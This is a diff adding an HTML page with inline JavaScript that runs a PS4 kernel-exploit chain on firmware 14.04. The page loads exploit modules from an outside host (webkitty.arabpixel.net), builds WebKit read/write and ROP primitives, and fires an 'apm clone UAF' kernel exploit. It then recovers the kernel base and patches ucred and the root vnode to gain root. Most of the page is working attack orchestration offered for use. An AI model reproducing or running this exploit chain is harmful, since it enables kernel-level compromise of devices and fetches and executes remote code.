@@ -1,0 +1,349 @@
+<!doctype html>
+<html class="landing" lang="en">
+  <head>
+    <meta charset="utf-8" />
+    <meta name="viewport" content="width=device-width,initial-scale=1" />
+    <title>ps4 · kernel step</title>
+    <link rel="stylesheet" href="style.css" />
+    <style>
+      .stage { display:flex; justify-content:space-between; gap:10px; font:11px/1.7 var(--mono); color:var(--dim); border-bottom:1px solid var(--line); padding:2px 0; }
+      .stage b { color:var(--fg); font-weight:400; }
+      .ok { color:var(--ok); } .bad { color:var(--err); } .wait { color:var(--dim); } .cand { color:var(--busy); }
+      #log { max-height: 320px; }
+      .row2 { display:flex; gap:8px; }
+      .row2 .btn { flex:1; }
+      .btn2 { width:100%; margin-top:8px; }
+      .warn { font:11px/1.6 var(--mono); color:var(--err); margin-top:10px; }
+      .prev { font:11px/1.5 var(--mono); color:var(--dim); margin-top:10px; }
+      .btn[disabled] { opacity:.35; }
+    </style>
+  </head>
+  <body>
+    <div id="brand">
+      <b>kernel step</b>
+      <span class="credit">afterglow · 14.02 offsets on 14.04</span>
+    </div>
+
+    <div class="shell">
+      <main class="panel">
+        <p class="lede">can the <strong>apm clone UAF</strong> still fire on 14.04?</p>
+
+        <div class="field"><span>firmware</span><b id="fwline">detecting…</b></div>
+
+        <div id="stages" style="margin:10px 0 12px;"></div>
+
+        <div class="row2">
+          <button class="btn" id="run" type="button">run kernel step</button>
+          <button class="btn" id="copy" type="button">copy log</button>
+        </div>
+
+        <button class="btn btn2" id="jb" type="button" disabled>jailbreak (after ARW)</button>
+
+        <p class="status" id="status">idle</p>
+        <pre class="log" id="log"></pre>
+
+        <p class="warn">stage 5 runs a kernel exploit. a wrong offset panics (hard reset), it does not brick. every step is saved before it runs, so the log survives a reboot. stage 7 writes ucred — only press it after stage 5 says ARW.</p>
+
+        <div id="prev" class="prev"></div>
+
+        <a href="./" style="display:block;text-align:center;margin-top:8px;font:11px/1 var(--mono);color:var(--dim);text-decoration:none;">← launcher</a>
+        <a href="dmem.html" style="display:block;text-align:center;margin-top:6px;font:11px/1 var(--mono);color:var(--dim);text-decoration:none;">dmem probe →</a>
+      </main>
+    </div>
+
+    <script>
+    (function () {
+      "use strict";
+
+      var ORIGIN = "https://webkitty.arabpixel.net/src/wobkot/";
+      var CORE = ["misc.js", "ps4/impl.js", "userland.js"];
+      var STAGE4 = ["kernel.js", "ps4/afterglow.js"];
+      var SAVE_KEY = "kern_step_v1";
+
+      var $ = function (id) { return document.getElementById(id); };
+      var logEl = $("log"), statusEl = $("status"), stagesEl = $("stages");
+      var lines = [], readyForJb = false;
+
+      function log(msg, cls) {
+        lines.push(msg);
+        var d = document.createElement("div");
+        d.textContent = msg;
+        if (cls) d.className = cls;
+        logEl.appendChild(d);
+        logEl.scrollTop = logEl.scrollHeight;
+      }
+      function save(stageName) {
+        try {
+          localStorage.setItem(SAVE_KEY, JSON.stringify({
+            when: new Date().toISOString(), fw: label, stage: stageName,
+            lines: lines.slice(-200)
+          }));
+        } catch (e) {}
+      }
+
+      var STAGES = [
+        "load core modules",
+        "arw.init()",
+        "rop.init() + syscalls",
+        "load kernel.js + afterglow.js",
+        "afterglow: kernel ARW",
+        "derive kernel base",
+        "jailbreak (manual)"
+      ];
+      function resetStages() {
+        stagesEl.innerHTML = "";
+        STAGES.forEach(function (name, i) {
+          var row = document.createElement("div");
+          row.className = "stage";
+          row.id = "s" + (i + 1);
+          row.innerHTML = '<b>' + (i + 1) + ". " + name + '</b><span class="wait">waiting</span>';
+          stagesEl.appendChild(row);
+        });
+      }
+      function mark(n, state, text) {
+        var row = $("s" + n);
+        if (!row) return;
+        var span = row.querySelector("span");
+        span.className = state;
+        span.textContent = text || (state === "ok" ? "ok" : state === "bad" ? "FAILED" : "waiting");
+      }
+
+      // every line is persisted immediately: a panic still leaves the last step
+      window.logger = {
+        verbose: true, init: function () {},
+        info: function (m) { log("    " + m); save("auto"); },
+        error: function (m) { log("    [-] " + m, "bad"); save("auto"); },
+        debug: function (m) { log("    [*] " + m); save("auto"); }
+      };
+
+      function loadScript(src) {
+        return new Promise(function (res, rej) {
+          var s = document.createElement("script");
+          s.src = src; s.async = false;
+          s.onload = function () { res(); };
+          s.onerror = function () { rej(new Error("could not load " + src)); };
+          document.head.appendChild(s);
+        });
+      }
+
+      function detect() {
+        var ua = navigator.userAgent || "";
+        if (!/PlayStation 4/.test(ua)) return null;
+        var m = /PlayStation\s+4\/(\d+)\.(\d+)/.exec(ua);
+        if (!m) return null;
+        return { major: parseInt(m[1], 10), minor: parseInt(m[2], 16) };
+      }
+
+      /* ---------- base recovery ---------- */
+      function deriveBase() {
+        var tableOff = impl.k_kl_lock;                 // from the 14.02 bucket
+        var ptr = kernel_base.add(tableOff);           // undo afterglow's subtraction
+        var mask = new BInt("0xffffffffffe00000");     // ~0x1fffff, 2 MiB
+        var aligned = ptr.and(mask);
+        var off = ptr.sub(aligned);
+        var offNum = off.i;
+
+        log("    raw kl ptr      = " + ptr.toString());
+        log("    2 MiB floor     = " + aligned.toString());
+        log("    derived offset  = 0x" + offNum.toString(16));
+        log("    14.02 table off = 0x" + tableOff.toString(16));
+
+        if (offNum === tableOff) {
+          log("    MATCH: 14.04 k_kl_lock == 14.02 — base is exact", "ok");
+        } else if (offNum === tableOff + 0x100000) {
+          log("    AMBIGUOUS: base " + aligned.toString() + " with offset 0x" + offNum.toString(16), "cand");
+          log("    or base " + aligned.add(0x100000).toString() + " with the 14.02 offset", "cand");
+        } else {
+          log("    DRIFT: 14.04 k_kl_lock is 0x" + offNum.toString(16) + " (table had 0x" + tableOff.toString(16) + ")", "cand");
+          log("    taking the 2 MiB-aligned floor as base anyway", "cand");
+        }
+        kernel_base = aligned;
+        log("    kernel_base = " + kernel_base.toString(), "ok");
+      }
+
+      /* ---------- stage 5 ---------- */
+      async function boot() {
+        beginWork("loading");
+        try {
+          mark(1, "busy", "loading");
+          log("[1/7] loading core modules");
+          for (var i = 0; i < CORE.length; i++) {
+            log("    " + CORE[i]);
+            await loadScript(ORIGIN + CORE[i]);
+          }
+          mark(1, "ok");
+          log("[1/7] core modules loaded", "ok");
+
+          version.init();
+          log("    firmware " + version + " (impl bucket: 14." + (version.minor >= 2 ? "02" : "00") + ")");
+
+          mark(2, "busy", "running");
+          arw.init();
+          mark(2, "ok");
+          log("[2/7] arw.init() — JSC primitive up", "ok");
+
+          mark(3, "busy", "running");
+          rop.init();
+          mark(3, "ok");
+          log("[3/7] rop.init() — bases + syscalls ready", "ok");
+
+          mark(4, "busy", "loading");
+          for (var j = 0; j < STAGE4.length; j++) {
+            log("    " + STAGE4[j]);
+            await loadScript(ORIGIN + STAGE4[j]);
+          }
+          mark(4, "ok");
+          log("[4/7] kernel.js + afterglow.js loaded", "ok");
+          log("    k_kl_lock(14.02) = 0x" + impl.k_kl_lock.toString(16));
+
+          mark(5, "busy", "exploit");
+          log("[5/7] afterglow exploit_main() ...");
+          log("    this is the apm clone UAF — if the bug is patched, it throws;", "cand");
+          log("    if the struct layout moved, it may panic.", "cand");
+          save("before-exploit");
+          await exploit_main();
+          if (!kv) {
+            mark(5, "bad", "no ARW");
+            throw new Error("exploit returned without a kernel view");
+          }
+          mark(5, "ok");
+          log("[5/7] kernel read/write primitive is UP", "ok");
+
+          mark(6, "busy", "running");
+          log("[6/7] recovering kernel base by 2 MiB alignment");
+          save("before-base");
+          deriveBase();
+          mark(6, "ok");
+
+          mark(7, "wait", "press jailbreak");
+          readyForJb = true;
+          $("jb").disabled = false;
+          save("arw-ok");
+          log("");
+          log("RESULT: kernel ARW works on " + label + " — press 'jailbreak' next.", "ok");
+          statusEl.textContent = "kernel ARW";
+          statusEl.className = "status ok";
+        } catch (err) {
+          log("");
+          log("RESULT: stopped — " + err.message, "bad");
+          if (lines.join("\n").indexOf("Unable to run krop") >= 0) {
+            log("that message means the apm clone UAF no longer triggers — the bug is patched on " + label + ".", "bad");
+          }
+          save("error");
+          statusEl.textContent = "stopped";
+          statusEl.className = "status err";
+        }
+      }
+
+      /* ---------- stage 7 ---------- */
+      function doJailbreak() {
+        if (!readyForJb) return;
+        $("jb").disabled = true;
+        mark(7, "busy", "running");
+        save("before-jailbreak");
+        try {
+          log("[7/7] find_all_proc()");
+          find_all_proc();
+          log("    allproc = " + allproc, "ok");
+
+          var pre = fn.setuid.invoke(0);
+          log("    setuid(0) before = " + pre);
+
+          log("[7/7] jailbreak() — patching ucred + root vnode");
+          jailbreak();
+
+          var post = fn.setuid.invoke(0);
+          log("    setuid(0) after  = " + post, post === 0 ? "ok" : "bad");
+
+          if (post === 0) {
+            mark(7, "ok", "root");
+            log("JAILBROKEN — uid 0, fd_rdir/fd_jdir patched.", "ok");
+            log("reboot the console before running this page again.", "cand");
+            statusEl.textContent = "jailbroken";
+            statusEl.className = "status ok";
+          } else {
+            mark(7, "bad", "no root");
+            log("RESULT: patch executed but setuid still fails — ucred offsets moved.", "bad");
+            statusEl.textContent = "no root";
+            statusEl.className = "status err";
+          }
+          save("jb-done");
+        } catch (err) {
+          log("");
+          log("RESULT: jailbreak failed — " + err.message, "bad");
+          save("jb-error");
+          statusEl.textContent = "jb failed";
+          statusEl.className = "status err";
+        }
+      }
+
+      /* ---------- UI ---------- */
+      function beginWork(labelText) {
+        logEl.textContent = "";
+        lines = [];
+        resetStages();
+        statusEl.textContent = labelText;
+        statusEl.className = "status busy";
+      }
+
+      var fw = detect();
+      var label = fw ? fw.major + "." + fw.minor.toString(16).padStart(2, "0") : null;
+      resetStages();
+
+      if (!fw) {
+        $("fwline").textContent = "not a PS4";
+        log("detected pc!");
+        statusEl.textContent = "pc";
+        statusEl.className = "status err";
+      } else {
+        $("fwline").innerHTML = "<span class='ok'>" + label + "</span>";
+      }
+
+      (function restore() {
+        try {
+          var raw = localStorage.getItem(SAVE_KEY);
+          if (!raw) return;
+          var p = JSON.parse(raw);
+          var box = document.createElement("div");
+          box.innerHTML = "last run " + p.when + " (fw " + p.fw + ", stage <b>" + p.stage + "</b>)";
+          var btn = document.createElement("button");
+          btn.className = "btn"; btn.type = "button";
+          btn.textContent = "show last log"; btn.style.marginTop = "6px";
+          btn.addEventListener("click", function () {
+            logEl.textContent = "";
+            lines = [];
+            (p.lines || []).forEach(function (l) { log(l); });
+          });
+          $("prev").appendChild(box);
+          $("prev").appendChild(btn);
+        } catch (e) {}
+      })();
+
+      $("run").addEventListener("click", function () {
+        if (!fw) return;
+        $("run").disabled = true;
+        boot();
+      });
+
+      $("jb").addEventListener("click", doJailbreak);
+
+      $("copy").addEventListener("click", function () {
+        var text = lines.join("\n");
+        function fallback() {
+          var ta = document.createElement("textarea");
+          ta.value = text;
+          document.body.appendChild(ta); ta.select();
+          try { document.execCommand("copy"); } catch (e) {}
+          document.body.removeChild(ta);
+        }
+        if (navigator.clipboard && navigator.clipboard.writeText) {
+          navigator.clipboard.writeText(text).catch(fallback);
+        } else fallback();
+        statusEl.textContent = "log copied";
+      });
+
+      try { window.__boot = boot; window.__jb = doJailbreak; window.__derive = deriveBase; } catch (e) {}
+    })();
+    </script>
+  </body>
+</html>
